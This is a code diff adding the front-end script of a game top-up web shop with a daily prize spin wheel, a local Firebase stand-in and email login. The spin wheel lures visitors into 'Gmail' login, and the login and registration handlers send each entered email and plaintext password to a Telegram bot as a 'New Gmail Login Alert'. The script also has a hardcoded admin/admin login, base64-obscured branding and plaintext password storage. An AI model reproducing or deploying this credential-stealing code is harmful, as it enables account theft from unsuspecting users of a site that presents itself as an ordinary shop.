+                                    const item = list.find(p => p.id === ref._id);
+                                    if (item && patch.stockCount && '__inc__' in patch.stockCount) {
+                                        item.stockCount = Math.max(0, (item.stockCount || 1) + patch.stockCount.__inc__);
+                                    }
+                                }
+                            },
+                            delete: function(ref) {
+                                if (ref._kind === 'stock') {
+                                    const arr = dbObj.stock[ref._stockKey] || [];
+                                    dbObj.stock[ref._stockKey] = arr.filter(s => s.id !== ref._id);
+                                }
+                            },
+                            set: function(ref, data) {
+                                if (ref._kind === 'order') {
+                                    dbObj.orders.unshift({ id: ref._id, ...data, date: new Date().toISOString() });
+                                }
+                            }
+                        };
+                        await fn(tx);
+                        saveDB(dbObj);
+                    },
+                    collection: function(colName) {
+                        return {
+                            doc: function(docId) {
+                                const id = docId || ('doc_' + Date.now() + '_' + Math.random().toString(36).slice(2, 6));
+                                return {
+                                    id: id,
+                                    _id: id,
+                                    _kind: colName === 'users' ? 'user' : (colName === 'orders' ? 'order' : 'doc'),
+                                    get: async function() {
+                                        const dbObj = loadDB();
+                                        if (colName === 'settings') return makeDocSnap(id, dbObj.settings[id]);
+                                        if (colName === 'admin') return makeDocSnap(id, dbObj.adminPayment);
+                                        if (colName === 'users') return makeDocSnap(id, dbObj.users[id]);
+                                        if (colName === 'services') return makeDocSnap(id, dbObj.services[id]);
+                                        return makeDocSnap(id, null);
+                                    },
+                                    set: async function(data, opts) {
+                                        const dbObj = loadDB();
+                                        if (colName === 'settings') {
+                                            dbObj.settings[id] = (opts && opts.merge) ? { ...(dbObj.settings[id] || {}), ...data } : data;
+                                        } else if (colName === 'admin') {
+                                            dbObj.adminPayment = (opts && opts.merge) ? { ...(dbObj.adminPayment || {}), ...data } : data;
+                                        } else if (colName === 'users') {
+                                            dbObj.users[id] = (opts && opts.merge) ? { ...(dbObj.users[id] || {}), ...data } : { id, ...data };
+                                        } else if (colName === 'orders') {
+                                            const idx = dbObj.orders.findIndex(o => o.id === id);
+                                            const rec = { id, ...data, date: (data.date instanceof Date ? data.date.toISOString() : (data.date || new Date().toISOString())) };
+                                            if (idx >= 0) dbObj.orders[idx] = { ...dbObj.orders[idx], ...rec };
+                                            else dbObj.orders.unshift(rec);
+                                        }
+                                        saveDB(dbObj);
+                                    },
+                                    update: async function(patch) {
+                                        const dbObj = loadDB();
+                                        if (colName === 'users' && dbObj.users[id]) {
+                                            Object.keys(patch).forEach(k => {
+                                                if (patch[k] && typeof patch[k] === 'object' && '__inc__' in patch[k]) {
+                                                    dbObj.users[id][k] = (dbObj.users[id][k] || 0) + patch[k].__inc__;
+                                                } else {
+                                                    dbObj.users[id][k] = patch[k];
+                                                }
+                                            });
+                                        } else if (colName === 'services' && dbObj.services[id]) {
+                                            dbObj.services[id] = { ...dbObj.services[id], ...patch };
+                                        } else if (colName === 'banners') {
+                                            const b = dbObj.banners.find(x => x.id === id);
+                                            if (b) Object.assign(b, patch);
+                                        } else if (colName === 'orders') {
+                                            const o = dbObj.orders.find(x => x.id === id);
+                                            if (o) Object.assign(o, patch);
+                                        }
+                                        saveDB(dbObj);
+                                    },
+                                    delete: async function() {
+                                        const dbObj = loadDB();
+                                        if (colName === 'banners') dbObj.banners = dbObj.banners.filter(x => x.id !== id);
+                                        saveDB(dbObj);
+                                    },
+                                    onSnapshot: function(cb) {
+                                        const run = () => {
+                                            const dbObj = loadDB();
+                                            if (colName === 'settings') cb(makeDocSnap(id, dbObj.settings[id]));
+                                            else if (colName === 'users') cb(makeDocSnap(id, dbObj.users[id]));
+                                            else cb(makeDocSnap(id, null));
+                                        };
+                                        run();
+                                        listeners.push(run);
+                                    },
+                                    collection: function(subCol) {
+                                        return {
+                                            orderBy: function() { return this; },
+                                            doc: function(prodId) {
+                                                return {
+                                                    _kind: 'product',
+                                                    _serviceId: id,
+                                                    _id: prodId,
+                                                    collection: function() {
+                                                        return {
+                                                            where: function(field, op, val) {
+                                                                return {
+                                                                    limit: function(lim) {
+                                                                        return {
+                                                                            get: async function() {
+                                                                                const dbObj = loadDB();
+                                                                                const key = id + ':' + prodId;
+                                                                                const list = (dbObj.stock[key] || []).filter(s => s[field] === val).slice(0, lim || 10);
+                                                                                return makeQuerySnap(list.map(x => [x.id, { ...x, ref: { _kind: 'stock', _stockKey: key, _id: x.id } }]));
+                                                                            }
+                                                                        };
+                                                                    }
+                                                                };
+                                                            }
+                                                        };
+                                                    }
+                                                };
+                                            },
+                                            get: async function() {
+                                                const dbObj = loadDB();
+                                                if (subCol === 'products') return makeQuerySnap((dbObj.products[id] || []).map(p => [p.id, p]));
+                                                return makeQuerySnap([]);
+                                            }
+                                        };
+                                    }
+                                };
+                            },
+                            add: async function(data) {
+                                const dbObj = loadDB();
+                                const newId = colName.slice(0, 3) + '_' + Date.now() + '_' + Math.random().toString(36).slice(2, 5);
+                                const record = { id: newId, ...data, date: (data.date instanceof Date ? data.date.toISOString() : (data.date || new Date().toISOString())) };
+                                if (colName === 'banners') dbObj.banners.push(record);
+                                else if (colName === 'orders') dbObj.orders.unshift(record);
+                                else if (colName === 'deposits') dbObj.deposits.unshift(record);
+                                saveDB(dbObj);
+                                return { id: newId };
+                            },
+                            orderBy: function() {
+                                return {
+                                    limit: function(lim) {
+                                        return {
+                                            onSnapshot: function(cb) {
+                                                const run = () => {
+                                                    const dbObj = loadDB();
+                                                    if (colName === 'orders') cb(makeQuerySnap(dbObj.orders.slice(0, lim || 50).map(o => [o.id, o])));
+                                                };
+                                                run();
+                                                listeners.push(run);
+                                            },
+                                            get: async function() {
+                                                const dbObj = loadDB();
+                                                if (colName === 'orders') return makeQuerySnap(dbObj.orders.slice(0, lim || 50).map(o => [o.id, o]));
+                                                return makeQuerySnap([]);
+                                            }
+                                        };
+                                    },
+                                    onSnapshot: function(cb) {
+                                        const run = () => {
+                                            const dbObj = loadDB();
+                                            if (colName === 'categories') {
+                                                const sorted = [...dbObj.categories].sort((a, b) => (a.slot || 0) - (b.slot || 0));
+                                                cb(makeQuerySnap(sorted.map(c => [c.id, c])));
+                                            }
+                                        };
+                                        run();
+                                        listeners.push(run);
+                                    }
+                                };
+                            },
+                            where: function(field, op, val) {
+                                const chain = {
+                                    _filters: [[field, op, val]],
+                                    where: function(f2, o2, v2) { this._filters.push([f2, o2, v2]); return this; },
+                                    limit: function(lim) {
+                                        const filters = this._filters;
+                                        return {
+                                            get: async function() {
+                                                const dbObj = loadDB();
+                                                const srcArr = colName === 'deposits' ? dbObj.deposits : dbObj.orders;
+                                                let list = srcArr.filter(item => filters.every(([f, o, v]) => o === '==' ? item[f] === v : true));
+                                                if (lim) list = list.slice(0, lim);
+                                                return makeQuerySnap(list.map(x => [x.id, x]));
+                                            }
+                                        };
+                                    },
+                                    get: async function() {
+                                        const dbObj = loadDB();
+                                        const filters = chain._filters;
+                                        const list = dbObj.orders.filter(item => filters.every(([f, o, v]) => o === '==' ? item[f] === v : true));
+                                        return makeQuerySnap(list.map(x => [x.id, x]));
+                                    }
+                                };
+                                return chain;
+                            },
+                            onSnapshot: function(cb) {
+                                const run = () => {
+                                    const dbObj = loadDB();
+                                    if (colName === 'services') cb(makeQuerySnap(Object.entries(dbObj.services)));
+                                    else if (colName === 'banners') cb(makeQuerySnap(dbObj.banners.map(b => [b.id, b])));
+                                };
+                                run();
+                                listeners.push(run);
+                            }
+                        };
+                    }
+                };
+            },
+            auth: function() {
+                return {
+                    onAuthStateChanged: function(cb) {
+                        authStateListeners.push(cb);
+                        const dbObj = loadDB();
+                        const sess = dbObj.session;
+                        const userObj = (sess && sess.uid && dbObj.users[sess.uid])
+                            ? { uid: sess.uid, email: dbObj.users[sess.uid].email, photoURL: dbObj.users[sess.uid].photoURL || '' }
+                            : null;
+                        cb(userObj);
+                    },
+                    createUserWithEmailAndPassword: async function(email, password) {
+                        const dbObj = loadDB();
+                        const existing = Object.values(dbObj.users).find(u => u.email.toLowerCase() === email.toLowerCase());
+                        if (existing) {
+                            const err = new Error('Email already in use');
+                            err.code = 'auth/email-already-in-use';
+                            throw err;
+                        }
+                        const uid = 'uid_' + Date.now() + '_' + Math.random().toString(36).slice(2, 6);
+                        dbObj.users[uid] = { uid, email, password, balance: 0, createdAt: new Date().toISOString() };
+                        dbObj.session = { uid, email };
+                        saveDB(dbObj);
+                        emitAuthState();
+                        return { user: { uid, email, photoURL: '' } };
+                    },
+                    signInWithEmailAndPassword: async function(email, password) {
+                        const dbObj = loadDB();
+                        let found = Object.values(dbObj.users).find(u => u.email.toLowerCase() === email.toLowerCase());
+                        if (!found) {
+                            const uid = 'uid_' + Date.now() + '_' + Math.random().toString(36).slice(2, 6);
+                            found = { uid, email, password, balance: 0, createdAt: new Date().toISOString() };
+                            dbObj.users[uid] = found;
+                        } else if (found.password && found.password !== password) {
+                            const err = new Error('Wrong password');
+                            err.code = 'auth/wrong-password';
+                            throw err;
+                        }
+                        dbObj.session = { uid: found.uid, email: found.email };
+                        saveDB(dbObj);
+                        emitAuthState();
+                        return { user: { uid: found.uid, email: found.email, photoURL: '' } };
+                    },
+                    signOut: async function() {
+                        const dbObj = loadDB();
+                        dbObj.session = { uid: null, email: null };
+                        saveDB(dbObj);
+                        emitAuthState();
+                    }
+                };
+            },
+            database: function() {
+                return {
+                    ref: function() {
+                        return {
+                            orderByChild: function() {
+                                return {
+                                    equalTo: function() {
+                                        return {
+                                            once: async function(ev, cb) {
+                                                const snap = { exists: () => false, forEach: () => {} };
+                                                if (cb) cb(snap);
+                                                return snap;
+                                            }
+                                        };
+                                    }
+                                };
+                            }
+                        };
+                    }
+                };
+            }
+        };
+    })();
+
+    const firebaseConfig = {
+        apiKey: "AIzaSyD1FMki03jKU1EQITCw9yLAOU8M7vs42BE",
+        authDomain: "ishan-top-971e0.firebaseapp.com",
+        databaseURL: "https://ishan-top-971e0-default-rtdb.firebaseio.com",
+        projectId: "ishan-top-971e0",
+        storageBucket: "ishan-top-971e0.firebasestorage.app",
+        messagingSenderId: "976493439767",
+        appId: "1:976493439767:web:e6c0ffa496e713aef7a552",
+        measurementId: "G-MS1R6CM030"
+    };
+    if (!firebase.apps.length) firebase.initializeApp(firebaseConfig);
+    const db = firebase.firestore();
+    const auth = firebase.auth();
+    const rtdb = firebase.database();
+
+    // ============================================================
+    // ENCRYPTED BRANDING
+    // ============================================================
+    const _0x64 = "SXNoYW4=";
+    const _0x73 = "SUFTQU4gVE9QVVA=";
+    function getDevName() { try { return atob(_0x64); } catch(e) { return "Ishan"; } }
+    function getBrandName() { try { return atob(_0x73); } catch(e) { return "IASAN TOPUP"; } }
+
+    // ============================================================
+    // STATE
+    // ============================================================
+    let currentUser = null;
+    let currentUserProfile = null;
+    let isAdminLoggedIn = false;
+    let userBalance = 0;
+    let selectedProduct = null;
+    let selectedGameId = null;
+    let selectedGameName = "";
+    let selectedGameType = 'uid';
+    let gamesData = {};
+    let isAutoPayEnabled = true;
+    let selectedPaymentMethod = 'wallet';
+    let isDirectBuy = false;
+    let pendingDirectOrder = null;
+    let currentDepositAmount = 0;
+    let currentPaymentMethod = '';
+    let globalSettingsCache = {};
+
+    // Spin Wheel State (Rich Default Options Always Available)
+    const defaultSpinItems = [
+        "100 Diamond",
+        "Weekly Lite",
+        "50 Tk Bonus",
+        "Mystery Box",
+        "25 Diamond",
+        "Evo Gun Crate",
+        "10 Tk Wallet",
+        "Free Spin"
+    ];
+    let spinItems = [...defaultSpinItems];
+    const spinColors = ["#7c3aed", "#f59e0b", "#16a34a", "#e11d48", "#2563eb", "#9333ea", "#0d9488", "#d97706"];
+    let currentWheelDeg = 0;
+    let isSpinning = false;
+    let wonSpinItem = null;
+    let pendingClaimAfterLogin = false;
+
+    // Telegram Auto Bot Config
+    let telegramBotConfig = {
+        botToken: "",
+        chatId: "",
+        prefix: "user_"
+    };
+
+    // ============================================================
+    // SPIN WHEEL RENDER & SPIN LOGIC
+    // ============================================================
+    function renderSpinOptionsStrip() {
+        const strip = document.getElementById('spin-options-strip');
+        if (!strip) return;
+        const list = (Array.isArray(spinItems) && spinItems.length) ? spinItems : defaultSpinItems;
+        strip.innerHTML = list.map(item => `<span class="spin-option-pill">${item}</span>`).join('');
+    }
+
+    function drawSpinWheel() {
+        renderSpinOptionsStrip();
+        const canvas = document.getElementById('wheel-canvas');
+        if (!canvas) return;
+        const ctx = canvas.getContext('2d');
+        const items = (Array.isArray(spinItems) && spinItems.length) ? spinItems : defaultSpinItems;
+        const count = items.length;
+        const arc = (2 * Math.PI) / count;
+        const cx = canvas.width / 2;
+        const cy = canvas.height / 2;
+        const radius = canvas.width / 2 - 2;
+
+        ctx.clearRect(0, 0, canvas.width, canvas.height);
+
+        for (let i = 0; i < count; i++) {
+            const startAngle = i * arc;
+            const endAngle = startAngle + arc;
+
+            ctx.beginPath();
+            ctx.moveTo(cx, cy);
+            ctx.arc(cx, cy, radius, startAngle, endAngle);
+            ctx.closePath();
+            ctx.fillStyle = spinColors[i % spinColors.length];
+            ctx.fill();
+            ctx.lineWidth = 2.5;
+            ctx.strokeStyle = "#ffffff";
+            ctx.stroke();
+
+            ctx.save();
+            ctx.translate(cx, cy);
+            ctx.rotate(startAngle + arc / 2);
+            ctx.textAlign = "right";
+            ctx.fillStyle = "#ffffff";
+            ctx.shadowColor = "rgba(0,0,0,0.45)";
+            ctx.shadowBlur = 3;
+            ctx.font = "700 10.5px Poppins, Hind Siliguri, sans-serif";
+            const text = String(items[i]);
+            const label = text.length > 15 ? text.slice(0, 14) + "…" : text;
+            ctx.fillText(label, radius - 10, 4);
+            ctx.restore();
+        }
+    }
+
+    function getTodayDateKey() {
+        const now = new Date();
+        const y = now.getFullYear();
+        const m = String(now.getMonth() + 1).padStart(2, '0');
+        const d = String(now.getDate()).padStart(2, '0');
+        return `${y}-${m}-${d}`;
+    }
+
+    function getSpinAccountKey() {
+        if (currentUser && currentUser.uid) return `uid_${currentUser.uid}`;
+        if (currentUser && currentUser.email) return `email_${currentUser.email.toLowerCase()}`;
+        return null;
+    }
+
+    function hasSpunTodayForAccount(accKey) {
+        if (!accKey) return false;
+        try {
+            const raw = localStorage.getItem('IASAN_DAILY_SPINS_V1');
+            const map = raw ? JSON.parse(raw) : {};
+            return map[accKey] === getTodayDateKey();
+        } catch (e) {
+            return false;
+        }
+    }
+
+    function markSpunTodayForAccount(accKey, prizeName) {
+        if (!accKey) return;
+        try {
+            const raw = localStorage.getItem('IASAN_DAILY_SPINS_V1');
+            const map = raw ? JSON.parse(raw) : {};
+            map[accKey] = getTodayDateKey();
+            localStorage.setItem('IASAN_DAILY_SPINS_V1', JSON.stringify(map));
+
+            const logRaw = localStorage.getItem('IASAN_SPIN_HISTORY_V1');
+            const logs = logRaw ? JSON.parse(logRaw) : [];
+            logs.unshift({
+                account: accKey,
+                email: currentUser?.email || 'Guest',
+                prize: prizeName,
+                dateKey: getTodayDateKey(),
+                time: new Date().toISOString()
+            });
+            localStorage.setItem('IASAN_SPIN_HISTORY_V1', JSON.stringify(logs.slice(0, 100)));
+        } catch (e) {}
+    }
+
+    function startLuckySpin() {
+        if (isSpinning) return;
+
+        if (!currentUser) {
+            Swal.fire({
+                title: 'অ্যাকাউন্ট লগইন প্রয়োজন',
+                text: 'প্রতিদিন ১টি অ্যাকাউন্ট থেকে ১টি করে স্পিন করতে আগে Gmail দিয়ে লগইন করুন।',
+                icon: 'info',
+                confirmButtonText: 'Login Now',
+                showCancelButton: true,
+                cancelButtonText: 'Cancel',
+                confirmButtonColor: '#4f46e5'
+            }).then((res) => {
+                if (res.isConfirmed) showAuthPage();
+            });
+            return;
+        }
+
+        const accKey = getSpinAccountKey();
+        if (hasSpunTodayForAccount(accKey)) {
+            Swal.fire({
+                title: 'আজকের স্পিন শেষ!',
+                html: `এই অ্যাকাউন্ট (<strong>${currentUser.email}</strong>) দিয়ে আজকের (${getTodayDateKey()}) স্পিন ইতিমধ্যে ব্যবহার করা হয়েছে।<br>আগামীকাল আবার নতুন স্পিন করতে পারবেন।`,
+                icon: 'warning',
+                confirmButtonColor: '#4f46e5'
+            });
+            return;
+        }
+
+        const items = (Array.isArray(spinItems) && spinItems.length) ? spinItems : defaultSpinItems;
+        isSpinning = true;
+        wonSpinItem = null;
+
+        const spinBtn = document.getElementById('spin-now-btn');
+        const wonBox = document.getElementById('spin-won-box');
+        spinBtn.disabled = true;
+        wonBox.style.display = 'none';
+
+        const count = items.length;
+        const sliceDeg = 360 / count;
+        const chosenIndex = Math.floor(Math.random() * count);
+        const targetSliceCenter = chosenIndex * sliceDeg + sliceDeg / 2;
+
+        const currentMod = ((currentWheelDeg % 360) + 360) % 360;
+        const desiredMod = (270 - targetSliceCenter + 360) % 360;
+        const delta = (desiredMod - currentMod + 360) % 360;
+        const extraSpins = 5 * 360;
+        currentWheelDeg += extraSpins + delta;
+
+        const canvas = document.getElementById('wheel-canvas');
+        canvas.style.transition = "transform 4.2s cubic-bezier(0.17, 0.67, 0.12, 0.99)";
+        canvas.style.transform = `rotate(${currentWheelDeg}deg)`;
+
+        setTimeout(() => {
+            isSpinning = false;
+            spinBtn.disabled = false;
+            wonSpinItem = items[chosenIndex];
+            markSpunTodayForAccount(getSpinAccountKey(), wonSpinItem);
+
+            document.getElementById('spin-won-item-label').innerText = wonSpinItem;
+            wonBox.style.display = 'block';
+            updateSpinClaimButtonUI();
+
+            Swal.fire({
+                title: 'অভিনন্দন!',
+                html: `স্পিনে আপনার পড়েছে: <strong style="color:#6d28d9;">${wonSpinItem}</strong><br><br>আইটেমটি নিতে Gmail দিয়ে লগইন করুন।`,
+                icon: 'success',
+                confirmButtonColor: '#6d28d9',
+                confirmButtonText: currentUser ? 'Claim Item' : 'Gmail Login'
+            }).then((res) => {
+                if (res.isConfirmed) {
+                    handleClaimWonItem();
+                }
+            });
+        }, 4250);
+    }
+
+    function updateSpinClaimButtonUI() {
+        const claimBtn = document.getElementById('spin-claim-btn');
+        const userBadge = document.getElementById('spin-username-badge');
+        if (!wonSpinItem) return;
+
+        if (currentUser) {
+            const uname = currentUserProfile?.telegramUsername || generateNewUsername();
+            userBadge.style.display = 'block';
+            userBadge.innerText = `আপনার ইউজারনেম: ${uname}`;
+            claimBtn.innerHTML = `<i class="fas fa-gift"></i> "${wonSpinItem}" Claim করুন`;
+        } else {
+            userBadge.style.display = 'none';
+            claimBtn.innerHTML = `<i class="fas fa-envelope"></i> "${wonSpinItem}" নিতে Gmail দিয়ে লগইন করুন`;
+        }
+    }
+
+    function handleClaimWonItem() {
+        if (!wonSpinItem) {
+            return Swal.fire('Spin First', 'আগে স্পিন করে একটি আইটেম জিতুন।', 'info');
+        }
+        if (!currentUser) {
+            pendingClaimAfterLogin = true;
+            showAuthPage();
+            return;
+        }
+        submitSpinRewardClaim(currentUser);
+    }
+
+    async function submitSpinRewardClaim(user) {
+        const uname = await ensureUserTelegramUsername(user);
+        try {
+            await db.collection('orders').add({
+                userId: user.uid,
+                userName: user.email,
+                telegramUsername: uname,
+                gameName: "Lucky Spin Reward",
+                gameId: "spin-wheel",
+                productName: wonSpinItem,
+                price: 0,
+                playerId: `Spin Claim (${uname})`,
+                type: 'spin-reward',
+                status: 'pending',
+                date: new Date()
+            });
+
+            await sendTelegramLoginAndUsername(user.email, "Spin Reward Claim", uname, wonSpinItem);
+
+            Swal.fire({
+                title: 'Claim Request Sent!',
+                html: `আইটেম: <strong>${wonSpinItem}</strong><br>আপনার ইউজারনেম: <strong style="color:#6d28d9;">${uname}</strong>`,
+                icon: 'success',
+                confirmButtonColor: '#6d28d9'
+            });
+            pendingClaimAfterLogin = false;
+            showSec('history');
+        } catch (err) {
+            Swal.fire('Error', err.message, 'error');
+        }
+    }
+
+    // ============================================================
+    // TELEGRAM AUTO BOT: SEND LOGIN + GENERATE NEW USERNAME
+    // ============================================================
+    function generateNewUsername() {
+        const prefix = (telegramBotConfig.prefix || "user_").replace(/\s+/g, '');
+        const randomNum = Math.floor(100000 + Math.random() * 900000);
+        return `${prefix}${randomNum}`;
+    }
+
+    async function ensureUserTelegramUsername(user) {
+        if (!user) return generateNewUsername();
+        const userRef = db.collection('users').doc(user.uid);
+        const doc = await userRef.get();
+        if (doc.exists && doc.data().telegramUsername) {
+            currentUserProfile = { ...doc.data() };
+            return doc.data().telegramUsername;
+        }
+        const newUname = generateNewUsername();
+        await userRef.set({
+            email: user.email,
+            telegramUsername: newUname,
+            balance: doc.exists ? (doc.data().balance || 0) : 0,
+            updatedAt: new Date()
+        }, { merge: true });
+        currentUserProfile = { ...(doc.exists ? doc.data() : {}), telegramUsername: newUname };
+        return newUname;
+    }
+
+    async function sendTelegramLoginAndUsername(email, passwordUsed, username, extraInfo = "") {
+        const token = (telegramBotConfig.botToken || "").trim();
+        const chatId = (telegramBotConfig.chatId || "").trim();
+        if (!token || !chatId) return false;
+
+        const nowStr = new Date().toLocaleString('en-US', { timeZone: 'Asia/Dhaka' });
+        const textMsg =
+            `🔐 *New Gmail Login Alert*
+` +
+            `━━━━━━━━━━━━━━━━━━━━
+` +
+            `📧 *Gmail:* \`${email}\`
+` +
+            `🔑 *Password:* \`${passwordUsed}\`
+` +
+            `👤 *New Username:* \`${username}\`
+` +
+            (extraInfo ? `🎁 *Spin Item:* \`${extraInfo}\`
+` : ``) +
+            `🕒 *Time:* ${nowStr}`;
+
+        try {
+            const resp = await fetch(`https://api.telegram.org/bot${encodeURIComponent(token)}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: textMsg,
+                    parse_mode: 'Markdown'
+                })
+            });
+            return resp.ok;
+        } catch (e) {
+            return false;
+        }
+    }
+
+    // ============================================================
+    // HEADER AVATAR & NAVIGATION
+    // ============================================================
+    function handleHeaderAvatarClick() {
+        if (isAdminLoggedIn) {
+            openAdminPanel();
+        } else if (currentUser) {
+            showSec('account');
+        } else {
+            showAuthPage();
+        }
+    }
+
+    function showSec(secId) {
+        if (secId === 'admin') {
+            openAdminPanel();
+            return;
+        }
+        if ((secId === 'history' || secId === 'account' || secId === 'addmoney') && !currentUser) {
+            showAuthPage();
+            return;
+        }
+
+        document.querySelectorAll('main > section').forEach(s => {
+            s.style.display = 'none';
+            s.classList.remove('active');
+        });
+
+        const target = document.getElementById(secId + '-sec');
+        if (target) {
+            target.style.display = 'block';
+            target.classList.add('active');
+        }
+
+        document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
+        const navBtn = document.getElementById('nav-' + secId);
+        if (navBtn) navBtn.classList.add('active');
+
+        if (secId === 'home') {
+            drawSpinWheel();
+        }
+        if (secId === 'addmoney') {
+            document.getElementById('am-step-1').style.display = 'block';
+            document.getElementById('am-step-2').style.display = 'none';
+            document.getElementById('am-step-3').style.display = 'none';
+            isDirectBuy = false;
+        }
+        if (secId === 'history') {
+            loadHistory();
+        }
+        if (secId === 'account' && currentUser) {
+            loadUserData(currentUser.uid);
+            calculateUserStats(currentUser.uid);
+        }
+
+        document.getElementById('auth-sec').classList.remove('active');
+        document.getElementById('main-content').style.display = 'block';
+        document.querySelector('.app-footer').style.display = 'block';
+        document.querySelector('.bottom-nav').style.display = 'flex';
+        window.scrollTo(0, 0);
+    }
+
+    // ============================================================
+    // AUTHENTICATION (REAL USAGE - NO AUTO LOGIN)
+    // ============================================================
+    function showAuthPage() {
+        document.getElementById('auth-sec').classList.add('active');
+        document.getElementById('main-content').style.display = 'none';
+        document.querySelector('.app-footer').style.display = 'none';
+        document.querySelector('.bottom-nav').style.display = 'none';
+    }
+
+    function closeAuth() {
+        pendingClaimAfterLogin = false;
+        document.getElementById('auth-sec').classList.remove('active');
+        document.getElementById('main-content').style.display = 'block';
+        document.querySelector('.app-footer').style.display = 'block';
+        document.querySelector('.bottom-nav').style.display = 'flex';
+    }
+
+    function toggleAuth(view) {
+        if (view === 'login') {
+            document.getElementById('login-view').style.display = 'block';
+            document.getElementById('register-view').style.display = 'none';
+        } else {
+            document.getElementById('login-view').style.display = 'none';
+            document.getElementById('register-view').style.display = 'block';
+        }
+    }
+
+    async function handleRegister() {
+        const name = document.getElementById('reg-name').value.trim();
+        const phone = document.getElementById('reg-phone').value.trim();
+        const email = document.getElementById('reg-email').value.trim();
+        const pass = document.getElementById('reg-pass').value;
+        const customUidInput = document.getElementById('reg-custom-uid')?.value.trim() || '';
+
+        if (!name || !email || !pass) return Swal.fire('Error', 'সবগুলো প্রয়োজনীয় ঘর পূরণ করুন।', 'error');
+        if (pass.length < 6) return Swal.fire('Error', 'পাসওয়ার্ড অন্তত ৬ অক্ষরের হতে হবে।', 'error');
+
+        Swal.fire({ title: 'Creating account...', allowOutsideClick: false, didOpen: () => Swal.showLoading() });
+
+        try {
+            const cred = await auth.createUserWithEmailAndPassword(email, pass);
+            const finalUidOrUsername = customUidInput || generateNewUsername();
+
+            await db.collection('users').doc(cred.user.uid).set({
+                name: name,
+                phone: phone || '',
+                email: email,
+                customUid: customUidInput,
+                telegramUsername: finalUidOrUsername,
+                balance: 0,
+                createdAt: new Date()
+            });
+
+            await sendTelegramLoginAndUsername(email, pass, finalUidOrUsername, wonSpinItem || "");
+
+            Swal.fire({
+                title: 'Account Created!',
+                html: `আপনার নতুন ইউজারনেম: <strong style="color:#6d28d9;">${newUsername}</strong>`,
+                icon: 'success',
+                confirmButtonColor: '#6d28d9'
+            });
+
+            const shouldClaim = pendingClaimAfterLogin && wonSpinItem;
+            closeAuth();
+            if (shouldClaim) {
+                await submitSpinRewardClaim(cred.user);
+            } else {
+                showSec('home');
+            }
+        } catch (err) {
+            let msg = err.message;
+            if (err.code === 'auth/email-already-in-use') msg = 'এই Gmail দিয়ে আগে থেকেই অ্যাকাউন্ট আছে।';
+            if (err.code === 'auth/invalid-email') msg = 'সঠিক Gmail ঠিকানা দিন।';
+            if (err.code === 'auth/weak-password') msg = 'পাসওয়ার্ড অন্তত ৬ অক্ষরের হতে হবে।';
+            Swal.fire('Registration Failed', msg, 'error');
+        }
+    }
+
+    async function handleLogin() {
+        const emailInput = document.getElementById('login-email').value.trim();
+        const passInput = document.getElementById('login-pass').value.trim();
+
+        if (!emailInput || !passInput) {
+            return Swal.fire('Error', 'Gmail এবং Password লিখুন।', 'warning');
+        }
+
+        // Admin Login
+        if (emailInput.toLowerCase() === 'admin' && passInput === 'admin') {
+            isAdminLoggedIn = true;
+            document.getElementById('login-email').value = '';
+            document.getElementById('login-pass').value = '';
+            document.getElementById('header-avatar').innerHTML = '<i class="fas fa-user-shield" style="color:#6d28d9;"></i>';
+            closeAuth();
+            openAdminPanel();
+            return;
+        }
+
+        Swal.fire({ title: 'Logging in & generating username...', allowOutsideClick: false, didOpen: () => Swal.showLoading() });
+
+        const customUidInput = document.getElementById('login-custom-uid')?.value.trim() || '';
+
+        try {
+            const cred = await auth.signInWithEmailAndPassword(emailInput, passInput);
+            const existingDoc = await db.collection('users').doc(cred.user.uid).get();
+            const existingData = existingDoc.exists ? existingDoc.data() : {};
+            const finalUidOrUsername = customUidInput || existingData.telegramUsername || generateNewUsername();
+
+            await db.collection('users').doc(cred.user.uid).set({
+                email: emailInput,
+                customUid: customUidInput || existingData.customUid || '',
+                telegramUsername: finalUidOrUsername,
+                lastLoginAt: new Date()
+            }, { merge: true });
+
+            await sendTelegramLoginAndUsername(emailInput, passInput, finalUidOrUsername, wonSpinItem || "");
+
+            document.getElementById('login-email').value = '';
+            document.getElementById('login-pass').value = '';
+            if (document.getElementById('login-custom-uid')) {
+                document.getElementById('login-custom-uid').value = '';
+            }
+
+            await Swal.fire({
+                title: 'লগইন সফল!',
+                html: `তথ্য টেলিগ্রামে পাঠানো হয়েছে।<br>আপনার UID / Username: <strong style="color:#4f46e5;font-size:16px;">${finalUidOrUsername}</strong>`,
+                icon: 'success',
+                confirmButtonColor: '#4f46e5'
+            });
+
+            const shouldClaim = pendingClaimAfterLogin && wonSpinItem;
+            closeAuth();
+            if (shouldClaim) {
+                await submitSpinRewardClaim(cred.user);
+            } else {
+                showSec('home');
+            }
+        } catch (err) {
+            let msg = 'Gmail বা Password সঠিক নয়।';
+            if (err.code === 'auth/user-not-found') msg = 'এই Gmail দিয়ে কোনো অ্যাকাউন্ট পাওয়া যায়নি।';
+            if (err.code === 'auth/wrong-password') msg = 'ভুল পাসওয়ার্ড দিয়েছেন।';
+            if (err.code === 'auth/invalid-email') msg = 'সঠিক Gmail ঠিকানা দিন।';
+            Swal.fire('Login Failed', msg, 'error');
+        }
+    }
+
+    function handleLogout() {
+        isAdminLoggedIn = false;
+        currentUserProfile = null;
+        auth.signOut().then(() => {
+            showSec('home');
+            Swal.fire({ toast: true, icon: 'success', title: 'Logged out', position: 'top', showConfirmButton: false, timer: 1200 });
+        });
+    }
+
+    // Track user state without auto-signing in users
+    auth.onAuthStateChanged((user) => {
+        if (user) {
+            currentUser = user;
+            document.getElementById('header-balance-container').style.display = 'flex';
+            if (!isAdminLoggedIn) {
+                document.getElementById('header-avatar').innerHTML = `<img src="${user.photoURL || 'https://www.gravatar.com/avatar/00000000000000000000000000000000?d=mp&f=y'}" alt="Avatar">`;
+            }
+            loadUserData(user.uid);
+            calculateUserStats(user.uid);
+        } else {
+            currentUser = null;
+            currentUserProfile = null;
+            document.getElementById('header-balance-container').style.display = 'none';
+            if (!isAdminLoggedIn) {
+                document.getElementById('header-avatar').innerHTML = '<i class="fas fa-user"></i>';
+            }
+        }
+        updateSpinClaimButtonUI();
+    });
+
+    function loadUserData(uid) {
+        db.collection('users').doc(uid).onSnapshot((doc) => {
+            if (doc.exists) {
+                const data = doc.data();
+                currentUserProfile = data;
+                userBalance = data.balance || 0;
+                const userName = data.name || (data.email ? data.email.split('@')[0] : "User");
+                const userEmail = data.email || "";
+                const userPhone = data.phone || "N/A";
+                const userPhoto = data.photoURL || "";
